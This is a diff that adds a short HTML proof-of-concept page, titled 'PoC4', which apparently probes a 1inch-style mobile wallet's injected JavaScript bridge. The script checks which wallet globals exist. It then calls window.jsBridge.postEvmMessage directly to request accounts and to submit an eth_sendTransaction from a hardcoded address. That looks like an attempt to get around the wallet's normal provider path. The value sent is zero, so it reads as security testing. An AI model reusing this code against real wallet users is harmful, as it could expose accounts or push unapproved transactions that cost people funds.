@@ -1,0 +1,17 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC4</title></head><body>
+<h3>Top-frame bridge tx v2</h3><pre id="out"></pre>
+<script>
+const out=document.getElementById('out');
+function log(s){out.textContent+=s+"\n";}
+function st(tag){log(tag+" eth="+(typeof window.ethereum)+" ios="+(typeof window.OneInchIOSWallet)+" ethw="+(typeof window.OneInchEthereumWallet)+" bridge="+(typeof window.jsBridge));}
+st("t0");
+setTimeout(()=>st("t3"),3000);
+setTimeout(()=>{
+  st("t5");
+  window.jsBridge.postEvmMessage(JSON.stringify({id:400,jsonrpc:"2.0",method:"eth_requestAccounts",params:[]}));
+},5000);
+setTimeout(()=>{
+  log("sending tx");
+  window.jsBridge.postEvmMessage(JSON.stringify({id:401,jsonrpc:"2.0",method:"eth_sendTransaction",params:[{from:"0xB849E24167c39F2e78c632E556ad5A7323721ff8",to:"0x1111111111111111111111111111111111111111",value:"0x0"}]}));
+},8000);
+</script></body></html>
